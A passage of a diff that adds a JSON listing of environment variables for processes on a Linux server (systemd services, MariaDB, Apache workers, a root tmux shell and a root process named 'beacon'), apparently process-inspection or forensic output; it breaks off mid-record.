+      "comm": "systemd-udevd",
+      "args": "LISTEN_FDS 2"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "LISTEN_FDNAMES systemd-udevd-kernel.socket:systemd-udevd-control.socket"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "WATCHDOG_PID 370"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "WATCHDOG_USEC 180000000"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "USER root"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "INVOCATION_ID 7f5e799af5714d6087a5cb28306f9a92"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "JOURNAL_STREAM 9:2391"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "SYSTEMD_EXEC_PID 370"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/systemd-udevd.service/memory.pressure"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "FDSTORE 512"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "LISTEN_PID 682"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "LISTEN_FDS 1"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "LISTEN_FDNAMES systemd-networkd.socket"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "WATCHDOG_PID 682"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "WATCHDOG_USEC 180000000"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "USER systemd-network"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "LOGNAME systemd-network"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "INVOCATION_ID 3b3f8a0fa3f5483e9964ebe9a26dbdc8"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "JOURNAL_STREAM 9:5215"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "RUNTIME_DIRECTORY /run/systemd/netif"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "CREDENTIALS_DIRECTORY /run/credentials/systemd-networkd.service"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "SYSTEMD_EXEC_PID 682"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/systemd-networkd.service/memory.pressure"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "LISTEN_PID 741"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "LISTEN_FDS 1"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "LISTEN_FDNAMES dbus.socket"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "SYSTEMD_NSS_DYNAMIC_BYPASS 1"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "USER messagebus"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "LOGNAME messagebus"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "HOME /nonexistent"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "INVOCATION_ID 0312277185b0402aa5b15f8f15ee6a56"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "JOURNAL_STREAM 9:6226"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "SYSTEMD_EXEC_PID 741"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/dbus.service/memory.pressure"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "FDSTORE 768"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "WATCHDOG_PID 749"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "WATCHDOG_USEC 180000000"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "USER root"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "INVOCATION_ID 1670fb00416843bfa206b2c203de4792"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "JOURNAL_STREAM 9:6280"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "RUNTIME_DIRECTORY /run/systemd/inhibit:/run/systemd/seats:/run/systemd/sessions:/run/systemd/shutdown:/run/systemd/users"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "STATE_DIRECTORY /var/lib/systemd/linger"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "SYSTEMD_EXEC_PID 749"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/systemd-logind.service/memory.pressure"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "USER root"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "INVOCATION_ID 5fc07e3cbbbe4030a58ee64316574256"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "TERM linux"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "CREDENTIALS_DIRECTORY /run/credentials/getty@tty1.service"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "SYSTEMD_EXEC_PID 771"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/system-getty.slice/getty@tty1.service/memory.pressure"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "USER root"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "INVOCATION_ID c1ca925adaaf45d98c1d5ce1869cde75"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "JOURNAL_STREAM 9:5676"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "SYSTEMD_EXEC_PID 777"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/unattended-upgrades.service/memory.pressure"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "USER twin"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "LOGNAME twin"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "HOME /home/twin"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "INVOCATION_ID 3d03ffb6e64241e1adb4deed356f4a79"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "JOURNAL_STREAM 9:6660"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "SYSTEMD_EXEC_PID 831"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "XDG_SESSION_ID 2"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "XDG_RUNTIME_DIR /run/user/1000"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "XDG_SESSION_TYPE unspecified"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "XDG_SESSION_CLASS manager"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "args": "init /sbin/init"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "args": "TERM vt220"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "args": "drop_caps"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "args": "PATH /sbin:/usr/sbin:/bin:/usr/bin"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "args": "PWD /"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "args": "rootmnt /root"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "USER mysql"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "HOME /nonexistent"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "SYSTEMD_EXEC_PID 11021"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "LOGNAME mysql"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "JOURNAL_STREAM 9:20568"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/mariadb.service/memory.pressure"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "INVOCATION_ID 44830d01b16147bbb93f924b6ab1ce9e"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "PWD /"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "USER www-data"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "LOGNAME www-data"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "HOME /var/www"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "INVOCATION_ID 95a360aa2640465e9b4f3984330f53cd"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "JOURNAL_STREAM 9:22685"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "SYSTEMD_EXEC_PID 12646"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/apache-htcacheclean.service/memory.pressure"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "HTCACHECLEAN_SIZE 300M"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "HTCACHECLEAN_DAEMON_INTERVAL 120"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "HTCACHECLEAN_PATH /var/cache/apache2/mod_cache_disk"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "HTCACHECLEAN_OPTIONS -n"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "HTCACHECLEAN_MODE daemon"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "USER root"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "APACHE_RUN_DIR /var/run/apache2"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "SYSTEMD_EXEC_PID 13340"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "APACHE_PID_FILE /var/run/apache2/apache2.pid"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "JOURNAL_STREAM 9:24215"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/apache2.service/memory.pressure"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "INVOCATION_ID e7d51f076ead44d59212f6913d57ae2b"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "APACHE_LOCK_DIR /var/lock/apache2"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "LANG C"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "APACHE_RUN_USER www-data"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "APACHE_RUN_GROUP www-data"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "APACHE_LOG_DIR /var/log/apache2"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "PWD /"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "USER root"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "APACHE_RUN_DIR /var/run/apache2"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "SYSTEMD_EXEC_PID 13340"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "APACHE_PID_FILE /var/run/apache2/apache2.pid"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "JOURNAL_STREAM 9:24215"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/apache2.service/memory.pressure"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "INVOCATION_ID e7d51f076ead44d59212f6913d57ae2b"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "APACHE_LOCK_DIR /var/lock/apache2"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "LANG C"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "APACHE_RUN_USER www-data"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "APACHE_RUN_GROUP www-data"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "APACHE_LOG_DIR /var/log/apache2"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "PWD /"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "USER root"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "APACHE_RUN_DIR /var/run/apache2"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "SYSTEMD_EXEC_PID 13340"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "APACHE_PID_FILE /var/run/apache2/apache2.pid"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "JOURNAL_STREAM 9:24215"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/apache2.service/memory.pressure"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "INVOCATION_ID e7d51f076ead44d59212f6913d57ae2b"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "APACHE_LOCK_DIR /var/lock/apache2"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "LANG C"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "APACHE_RUN_USER www-data"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "APACHE_RUN_GROUP www-data"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "APACHE_LOG_DIR /var/log/apache2"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "PWD /"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "USER root"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "APACHE_RUN_DIR /var/run/apache2"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "SYSTEMD_EXEC_PID 13340"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "APACHE_PID_FILE /var/run/apache2/apache2.pid"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "JOURNAL_STREAM 9:24215"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/apache2.service/memory.pressure"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "INVOCATION_ID e7d51f076ead44d59212f6913d57ae2b"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "APACHE_LOCK_DIR /var/lock/apache2"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "LANG C"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "APACHE_RUN_USER www-data"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "APACHE_RUN_GROUP www-data"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "APACHE_LOG_DIR /var/log/apache2"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "PWD /"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "USER root"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "APACHE_RUN_DIR /var/run/apache2"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "SYSTEMD_EXEC_PID 13340"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "APACHE_PID_FILE /var/run/apache2/apache2.pid"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "JOURNAL_STREAM 9:24215"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/apache2.service/memory.pressure"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "INVOCATION_ID e7d51f076ead44d59212f6913d57ae2b"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "APACHE_LOCK_DIR /var/lock/apache2"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "LANG C"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "APACHE_RUN_USER www-data"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "APACHE_RUN_GROUP www-data"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "APACHE_LOG_DIR /var/log/apache2"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "PWD /"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "USER root"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "APACHE_RUN_DIR /var/run/apache2"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "SYSTEMD_EXEC_PID 13340"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "APACHE_PID_FILE /var/run/apache2/apache2.pid"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "JOURNAL_STREAM 9:24215"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/apache2.service/memory.pressure"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "INVOCATION_ID e7d51f076ead44d59212f6913d57ae2b"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "APACHE_LOCK_DIR /var/lock/apache2"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "LANG C"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "APACHE_RUN_USER www-data"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "APACHE_RUN_GROUP www-data"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "APACHE_LOG_DIR /var/log/apache2"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "PWD /"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "USER root"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "SUDO_COMMAND /usr/bin/tmux new-session -d -s p1hist bash --norc -i"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "TERM_PROGRAM_VERSION 3.5a"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "TMUX /tmp/tmux-0/default,13425,0"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "SUDO_COMMAND /usr/bin/tmux new-session -d -s p1hist bash --norc -i"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "TERM tmux-256color"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "USER root"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "TMUX_PANE %0"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "TERM_PROGRAM tmux"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "_ /usr/bin/bash"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "USER root"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "INVOCATION_ID de3b9a591c894894a55aaf19757934ba"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "JOURNAL_STREAM 9:25365"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "SYSTEMD_EXEC_PID 13461"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
